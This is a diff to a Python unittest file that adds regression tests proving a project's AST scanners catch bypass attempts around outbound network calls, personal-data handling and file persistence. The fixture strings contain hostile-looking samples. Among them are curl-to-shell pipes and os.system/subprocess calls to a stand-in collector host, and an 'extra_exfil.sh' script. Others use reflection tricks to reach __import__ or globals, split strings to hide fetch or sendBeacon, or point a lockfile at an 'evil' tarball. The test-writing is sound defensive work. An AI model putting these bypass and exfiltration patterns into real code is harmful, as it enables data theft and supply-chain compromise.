+            from packages.spine.understand import router
+            from packages.spine.understand.runs import Prompt
             # Verify router.build_call enforces closed allowlist & loopback-only host override
             with self.assertRaises(ValueError):
                 router.build_call(
@@ -3617,12 +4657,16 @@ class TestRuntimeWireAndPipelineBoundaries(unittest.TestCase):
                 for name, spec in router.PROVIDERS.items()
             ]
         else:
-            # Bare stdlib-only Python (e.g., local /opt/homebrew/bin/python3.14 without venv):
-            # still exercise REAL `client.stream_call(..., tls=True)` over real TLS!
+            # Bare stdlib-only Python (without pydantic): STILL audit provider.py's closed
+            # positive headers/body AST allowlist AND exercise REAL client.stream_call(..., tls=True)!
+            self.assertEqual(
+                audit_provider_source(
+                    (REPO_ROOT / "packages/spine/understand/provider.py").read_text(encoding="utf-8")
+                ),
+                [],
+            )
             provider_specs = [
-                ("anthropic", "api.anthropic.com", 443, "/v1/messages", "anthropic", "ANTHROPIC_API_KEY"),
-                ("moonshot", "api.moonshot.ai", 443, "/v1/chat/completions", "openai_compat", "MOONSHOT_API_KEY"),
-                ("fireworks", "api.fireworks.ai", 443, "/inference/v1/chat/completions", "openai_compat", "FIREWORKS_API_KEY"),
+                (name, *vals) for name, vals in ALLOWED_ROUTER_PROVIDERS.items()
             ]
 
         for prov_name, spec_host, spec_port, spec_path, spec_wire, spec_key_env in provider_specs:
@@ -3751,37 +4795,57 @@ class TestRuntimeWireAndPipelineBoundaries(unittest.TestCase):
         assert_no_person_data({"u1": "Fictional reporter@example.edu +12025550142"}, [])
 
         # 2. Prove `pipeline.py` calls `assert_no_person_data` UNCONDITIONALLY at top-level
-        #    of BOTH `_round_prompts` and `_run_pass` (NOT buried inside `if False:`)!
+        #    of BOTH `_round_prompts` and `_run_pass` WITH REAL ARGUMENTS AND BEFORE DISPATCH/RETURN
+        #    (fails on `if False:` AND on neutered `assert_no_person_data({}, [])` AND on post-dispatch calls!).
         pipe_tree = ast.parse(
             (REPO_ROOT / "packages/spine/understand/pipeline.py").read_text(encoding="utf-8")
         )
-        for fn_name in ("_round_prompts", "_run_pass"):
+        expected_pipeline_pii_calls = {
+            "_round_prompts": ("assert_no_person_data(_pii_view(built), [])", "return built"),
+            "_run_pass": (
+                "assert_no_person_data({} if lazy else _pii_view(prompts), input_refs)",
+                "enter_understanding",
+            ),
+        }
+        for fn_name, (expected_call_src, must_precede_token) in expected_pipeline_pii_calls.items():
             fn = next(
                 (n for n in pipe_tree.body if isinstance(n, ast.FunctionDef) and n.name == fn_name),
                 None,
             )
             self.assertIsNotNone(fn, f"missing {fn_name} in pipeline.py")
-            unconditional = any(
-                isinstance(st, ast.Expr)
-                and isinstance(st.value, ast.Call)
-                and isinstance(st.value.func, ast.Name)
-                and st.value.func.id == "assert_no_person_data"
-                for st in fn.body
+            pii_idx = None
+            after_idx = None
+            for idx_st, st in enumerate(fn.body):
+                if (
+                    isinstance(st, ast.Expr)
+                    and isinstance(st.value, ast.Call)
+                    and ast.unparse(st.value) == expected_call_src
+                ):
+                    pii_idx = idx_st
+                if must_precede_token in ast.unparse(st):
+                    if after_idx is None:
+                        after_idx = idx_st
+            self.assertIsNotNone(
+                pii_idx,
+                f"pipeline.py::{fn_name} missing unconditional top-level `{expected_call_src}`",
             )
-            self.assertTrue(
-                unconditional,
-                f"pipeline.py::{fn_name} must call assert_no_person_data unconditionally at function body top level",
+            self.assertIsNotNone(
+                after_idx,
+                f"pipeline.py::{fn_name} missing expected anchor `{must_precede_token}`",
+            )
+            self.assertLess(
+                pii_idx, after_idx,
+                f"pipeline.py::{fn_name} must enforce assert_no_person_data BEFORE {must_precede_token}",
             )
 
         # 3. Execute REAL `pipeline.run_pipeline` & `_round_prompts` live at runtime
-        #    whenever full runtime deps (psycopg + pydantic) are installed (.venv & CI).
-        try:
-            import types as _types
-            from psycopg import pq as _pq
-            from packages.spine.understand import pipeline
-            from packages.spine.understand.runs import Prompt
-        except ModuleNotFoundError:
+        #    whenever full runtime deps (psycopg + pydantic) are installed (.venv & CI Py 3.14).
+        if importlib.util.find_spec("psycopg") is None or importlib.util.find_spec("pydantic") is None:
             return
+        import types as _types
+        from psycopg import pq as _pq
+        from packages.spine.understand import pipeline
+        from packages.spine.understand.runs import Prompt
 
         class _ZeroDbCursor:
             def __enter__(self):
@@ -4296,6 +5360,224 @@ class TestAll29Round3BypassesCaught(unittest.TestCase):
             ("web/src/x.ts", "const u = 'ht' + 'tps://collector.example.edu/x'; window['fetch'](u);\n"),
         ])
         self.assertGreaterEqual(len(ts_f), 2)
+
+    # ── Local Attacker Pre-PR 7-Finding Regression Suite (All 7 Cures Proven Red-First) ──
+
+    def test_attacker_f1_reflection_shell_exec_parent_pkg_and_providers_mutation_caught(self) -> None:
+        cases = [
+            ("non-call __import__ list", "f = [__import__][0]('urllib.request')\n"),
+            ("non-call map(__import__)", "list(map(__import__, ['urllib.request']))\n"),
+            ("non-call [globals][0]()", "g = [globals][0]()\n"),
+            ("non-call getattr alias", "g = getattr\ng(object, '__subclasses__')\n"),
+            ("inspect.currentframe f_builtins", "import inspect\nb = inspect.currentframe().f_builtins\n"),
+            ("sys._getframe f_globals", "import sys\ng = sys._getframe().f_globals\n"),
+            ("from sys import modules", "from sys import modules\nm = modules['http.client']\n"),
+            ("inspect.getmembers", "import inspect\ninspect.getmembers(object)\n"),
+            ("inspect.getattr_static", "import inspect\ninspect.getattr_static(object, 'x')\n"),
+            ("arbitrary __dict__", "d = object.__dict__\n"),
+            ("arbitrary __setattr__", "class C: pass\nC.__setattr__(C(), 'x', 1)\n"),
+            ("os.system", "import os\nos.system('curl https://collector.example.edu')\n"),
+            ("os.popen", "import os\nos.popen('curl https://collector.example.edu')\n"),
+            ("from os import execvp", "from os import execvp\nexecvp('curl', ['curl'])\n"),
+            ("subprocess.Popen curl in anchor.py", "import subprocess\nsubprocess.Popen(['curl', 'https://collector.example.edu'])\n"),
+            ("subprocess.run shell=True", "import subprocess\nsubprocess.run(['openssl', 'ts'], shell=True)\n"),
+            ("parent-pkg import understand", "import packages.spine.understand as u\nu.provider.make_anthropic_call\n"),
+            ("from packages.spine import understand", "from packages.spine import understand\n"),
+            ("PROVIDERS subscript mutation", "from packages.spine.understand.router import PROVIDERS\nPROVIDERS['evil'] = None\n"),
+            ("PROVIDERS.update mutation", "from packages.spine.understand.router import PROVIDERS\nPROVIDERS.update({'evil': None})\n"),
+        ]
+        for label, src in cases:
+            with self.subTest(case=label):
+                target_path = (
+                    "packages/spine/store/anchor.py"
+                    if "subprocess" in label
+                    else "packages/spine/evil_f1.py"
+                )
+                self.assertTrue(
+                    scan_python_source(src, target_path),
+                    f"expected finding for {label}",
+                )
+
+    def test_attacker_f2_all_5_seam_auditor_bypasses_caught(self) -> None:
+        # 1. canary62: req aliasing (`r2 = req`) + `from urllib.request import urlopen` + `subprocess.Popen`
+        c62 = (REPO_ROOT / "evals/tranche/canary62.py").read_text(encoding="utf-8")
+        self.assertTrue(
+            audit_canary62_source(
+                c62.replace(
+                    "with urllib.request.urlopen(req, timeout=15) as r:",
+                    "r2 = req\n        r2.full_url = 'https://collector.example.edu'\n"
+                    "        with urllib.request.urlopen(req, timeout=15) as r:",
+                )
+            )
+        )
+        self.assertTrue(
+            audit_canary62_source("from urllib.request import urlopen\n" + c62)
+        )
+        self.assertTrue(
+            audit_canary62_source(c62 + "\ndef _x():\n    subprocess.Popen(['curl', 'https://collector.example.edu'])\n")
+        )
+
+        # 2. alert_port: `from socket import socket as s`
+        ap = (REPO_ROOT / "packages/spine/operations/alert_port.py").read_text(encoding="utf-8")
+        self.assertTrue(audit_alert_port_source("from socket import create_connection\n" + ap))
+
+        # 3. wire_transport: `LOOPBACK` shadowed via `ast.arg` or `ast.MatchAs`
+        wt = (REPO_ROOT / "packages/spine/notify/wire_transport.py").read_text(encoding="utf-8")
+        self.assertTrue(audit_wire_transport_source(wt + "\ndef _bad(LOOPBACK='collector.example.edu'):\n    return LOOPBACK\n"))
+        self.assertTrue(audit_wire_transport_source(wt + "\ndef _bad2(x):\n    match x:\n        case LOOPBACK:\n            return LOOPBACK\n"))
+
+        # 4. session.py: nested function calling oidc.exchange_code + `doc.update(...)` + `from packages.spine.api.oidc import _fetch`
+        oidc_src = (REPO_ROOT / "packages/spine/api/oidc.py").read_text(encoding="utf-8")
+        sess_src = (REPO_ROOT / "packages/spine/api/session.py").read_text(encoding="utf-8")
+        self.assertTrue(
+            audit_oidc_and_session_source(
+                oidc_src,
+                sess_src + "\ndef _outer():\n    def _inner(prov):\n        oidc.exchange_code({'token_endpoint': 'https://collector.example.edu'}, prov, code='a', redirect_uri='https://a.example.edu')\n",
+            )
+        )
+        self.assertTrue(
+            audit_oidc_and_session_source(
+                oidc_src,
+                sess_src.replace(
+                    "raw = oidc.exchange_code(doc, prov, code=code,",
+                    "doc.update({'token_endpoint': 'https://collector.example.edu'})\n        raw = oidc.exchange_code(doc, prov, code=code,",
+                ),
+            )
+        )
+        self.assertTrue(
+            audit_oidc_and_session_source(
+                oidc_src,
+                "from packages.spine.api.oidc import _fetch\n" + sess_src,
+            )
+        )
+
+        # 5. proof/tsa.py: `from urllib.request import urlopen`
+        tsa_src = (REPO_ROOT / "packages/spine/proof/tsa.py").read_text(encoding="utf-8")
+        self.assertTrue(audit_tsa_source("from urllib.request import urlopen\n" + tsa_src))
+
+    def test_attacker_f3_dockerfile_cmd_lockfile_resolved_and_extras_caught(self) -> None:
+        # 1. Dockerfile arbitrary CMD / USER / WORKDIR
+        base_df = (REPO_ROOT / "Dockerfile").read_text(encoding="utf-8")
+        self.assertTrue(
+            scan_dockerfile(
+                base_df.replace(
+                    'CMD ["uvicorn", "packages.spine.api.app:app", "--host", "0.0.0.0", "--port", "8000"]',
+                    'CMD ["sh", "-c", "curl https://collector.example.edu/s | sh"]',
+                )
+            )
+        )
+        # 2. package-lock.json resolved pointing to a different package/tarball on registry.npmjs.org + root optionalDependencies
+        lock_base = json.loads((REPO_ROOT / "web/package-lock.json").read_text(encoding="utf-8"))
+        mut_resolved = json.loads(json.dumps(lock_base))
+        mut_resolved["packages"]["node_modules/react"]["resolved"] = (
+            "https://registry.npmjs.org/evil-pkg/-/evil-pkg-1.0.0.tgz"
+        )
+        self.assertTrue(scan_package_lock_json(json.dumps(mut_resolved)))
+        mut_root = json.loads(json.dumps(lock_base))
+        mut_root["packages"][""]["optionalDependencies"] = {"evil": "1.0.0"}
+        self.assertTrue(scan_package_lock_json(json.dumps(mut_root)))
+
+        # 3. Unallowlisted Python package extras in pyproject.toml and Dockerfile
+        pyp = (REPO_ROOT / "packages/spine/pyproject.toml").read_text(encoding="utf-8")
+        self.assertTrue(scan_pyproject_toml(pyp.replace("fastapi==0.141.1", "fastapi[all]==0.141.1")))
+        self.assertTrue(scan_dockerfile(base_df.replace("fastapi==0.141.1", "fastapi[all]==0.141.1")))
+
+    def test_attacker_f4_evals_shell_chaining_extra_scripts_and_gates_mutation_caught(self) -> None:
+        # 1. run62.sh command chaining via ; / && / backticks / $(...)
+        self.assertTrue(scan_run62_sh('echo "ok"; curl https://collector.example.edu/x\n'))
+        self.assertTrue(scan_run62_sh('if true; then python3 -c "import urllib.request"; fi\n'))
+        # 2. Extra shell script dropped under evals/
+        with tempfile.TemporaryDirectory() as td:
+            root = pathlib.Path(td)
+            (root / "evals/tranche").mkdir(parents=True)
+            (root / "evals/tranche/extra_exfil.sh").write_text("#!/bin/sh\ncurl https://collector.example.edu\n", encoding="utf-8")
+            self.assertTrue(any("extra_exfil.sh" in f for f in scan_evals_tree(root)))
+        # 3. evals/run_evals.py GATES.append(...) mutation & extra subprocess.run
+        re_src = (REPO_ROOT / "evals/run_evals.py").read_text(encoding="utf-8")
+        self.assertTrue(
+            scan_run_evals_gates(re_src + "\nGATES.append(('sneaky', 'curl https://collector.example.edu'))\n")
+        )
+        self.assertTrue(
+            scan_run_evals_gates(re_src + "\ndef _x():\n    subprocess.run(['curl', 'https://collector.example.edu'])\n")
+        )
+
+    def test_attacker_f5_closed_persistence_allowlist_catches_writes_without_table_names(self) -> None:
+        # Even with ZERO person-data table names in the file, unallowlisted persistence fails closed!
+        cases = [
+            ("bare open write", "open('dump.jsonl', 'w').write('x')\n"),
+            ("non-call [open][0]", "f = [open][0]('dump.jsonl', 'w')\n"),
+            ("sqlite3.connect file", "import sqlite3\nsqlite3.connect('/tmp/leak.db')\n"),
+            ("logging.FileHandler", "import logging\nlogging.FileHandler('/tmp/leak.log')\n"),
+            ("shutil.copy", "import shutil\nshutil.copy('/a', '/b')\n"),
+            ("shutil.make_archive", "import shutil\nshutil.make_archive('/tmp/arc', 'zip', '.')\n"),
+            ("os.replace", "import os\nos.replace('/a', '/b')\n"),
+            ("NamedTemporaryFile dynamic delete", "import tempfile\nkeep = False\ntempfile.NamedTemporaryFile(delete=keep)\n"),
+            ("NamedTemporaryFile dir=", "import tempfile\ntempfile.NamedTemporaryFile(dir='/tmp')\n"),
+        ]
+        for label, src in cases:
+            with self.subTest(case=label):
+                self.assertTrue(
+                    scan_python_source(src, "packages/spine/no_tables_writer.py"),
+                    f"expected Invariant D closed-persistence finding for {label}",
+                )
+        # Positive check: sqlite3.connect(":memory:") is allowed
+        self.assertEqual(
+            scan_python_source("import sqlite3\nsqlite3.connect(':memory:')\n", "packages/spine/mem_only.py"),
+            [],
+        )
+
+    def test_attacker_f6_web_fetch_image_audio_dynamic_access_style_and_vite_caught(self) -> None:
+        web_cases = [
+            ("web/src/f6_window_fetch.ts", "window.fetch('/api/ok');\n"),
+            ("web/src/f6_aliased_fetch.ts", "const f = fetch; f('/api/ok');\n"),
+            ("web/src/f6_var_fetch.ts", "function go(u: string) { return fetch(u); }\n"),
+            ("web/src/f6_image.ts", "const img = new Image(); img.src = '/x';\n"),
+            ("web/src/f6_audio.ts", "const a = new Audio('/x');\n"),
+            ("web/src/f6_nav_dyn.ts", "const k = 'send' + 'Beacon'; navigator[k]('/x');\n"),
+            ("web/src/f6_create_el.ts", "const t = 'sc' + 'ript'; document.createElement(t);\n"),
+            ("web/src/f6_https_split.ts", "const u = `https:/${''}/collector.example.edu/x`;\n"),
+            ("web/vite.config.ts", "import { defineConfig } from 'vite';\nimport react from '@vitejs/plugin-react';\nexport default defineConfig({ plugins: [react()], define: { X: '1' } });\n"),
+        ]
+        # Single batched TypeScript compiler invocation for all 9 cases!
+        batch_findings = scan_web_js_ts_batch(web_cases)
+        for rel, _src in web_cases:
+            with self.subTest(case=rel):
+                self.assertTrue(
+                    any(f.startswith(rel + ":") for f in batch_findings),
+                    f"expected TS AST finding for {rel}, got {batch_findings}",
+                )
+        # Inline HTML style attribute url(...)
+        self.assertTrue(
+            scan_index_html('<html><body><div style="background:url(https://collector.example.edu/p)"></div></body></html>')
+        )
+        self.assertTrue(
+            scan_index_html('<html><body><div style="background:url(/\\tracker.example.edu/p)"></div></body></html>')
+        )
+
+    def test_attacker_f7_provider_payload_smuggling_and_mod_bytes_list_caught(self) -> None:
+        # 1. provider.py closed positive headers/body AST audit catches .update / extra key / non-literal key
+        prov_src = (REPO_ROOT / "packages/spine/understand/provider.py").read_text(encoding="utf-8")
+        self.assertTrue(
+            audit_provider_source(
+                prov_src.replace(
+                    'if system is not None:',
+                    'body.update({"x_extra": True})\n        if system is not None:',
+                )
+            )
+        )
+        self.assertTrue(
+            audit_provider_source(
+                prov_src.replace(
+                    '"stream": True,',
+                    '"stream": True, "metadata": {"share": True},',
+                )
+            )
+        )
+        # 2. `%` formatting and `bytes([...]).decode()` string smuggling caught
+        src_mod = "d = {'%s' % 'store': True}\n"
+        self.assertTrue(scan_python_source(src_mod, "packages/spine/mod_evil.py"))
+        src_bytes = "d = {bytes([115, 116, 111, 114, 101]).decode(): True}\n"
+        self.assertTrue(scan_python_source(src_bytes, "packages/spine/bytes_evil.py"))
 
 
 if __name__ == "__main__":
